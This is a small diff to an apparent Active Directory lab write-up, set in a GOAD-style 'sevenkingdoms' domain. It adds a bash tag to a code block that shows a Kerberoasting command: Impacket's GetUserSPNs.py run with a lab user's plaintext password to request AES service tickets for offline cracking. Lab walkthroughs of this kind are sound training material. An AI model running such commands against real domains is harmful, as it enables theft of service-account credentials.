@@ -64,7 +64,7 @@ MSSQLSvc/castelblack.north.sevenkingdoms.local:1433  sql_svc                    
 
 Unfortunately, I was unable to retrieve an rc4 ST hash. So I tried to retrieve AES hash.
 
-```
+```bash
 └─$ GetUserSPNs.py 'north.sevenkingdoms.local/robb.stark:sexywolfy' -dc-ip 192.168.56.11 -request -outputfile ServiceTickets.txt -no-rc4
 Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies 
 
